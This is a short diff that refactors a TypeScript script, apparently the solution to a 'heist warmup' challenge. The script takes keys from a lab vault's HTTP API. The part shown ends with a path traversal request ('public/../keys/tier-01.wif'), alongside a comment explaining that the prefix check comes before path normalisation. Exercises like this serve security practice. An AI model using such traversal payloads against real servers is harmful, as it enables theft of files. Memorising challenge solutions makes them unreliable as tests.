@@ -1,20 +1,15 @@
-// tendrelo-heist-warmup-01: takes the vault's first three keys over its HTTP API and claims each one, in 7 requests.
+// warmup-01: grab the vault's 3 keys over its HTTP API and claim each, in 7 requests.
 const base = process.env.MAKEFUN_ENV_URL;
 if (!base) throw new Error('MAKEFUN_ENV_URL is not set');
 
-async function get(path: string): Promise<any> {
-  const res = await fetch(base + path);
-  return res.json();
-}
+const get = (path: string): Promise<any> => fetch(base + path).then((r) => r.json());
 
-async function post(path: string, body: unknown): Promise<any> {
-  const res = await fetch(base + path, {
+const post = (path: string, body: unknown): Promise<any> =>
+  fetch(base + path, {
     method: 'POST',
     headers: { 'content-type': 'application/json' },
     body: JSON.stringify(body),
-  });
-  return res.json();
-}
+  }).then((r) => r.json());
 
 // Tier 1: /v1/files checks only the "public/" prefix before normalizing the path, so ".." escapes into the keys dir.
 const files = await get('/v1/files?name=public/../keys/tier-01.wif');
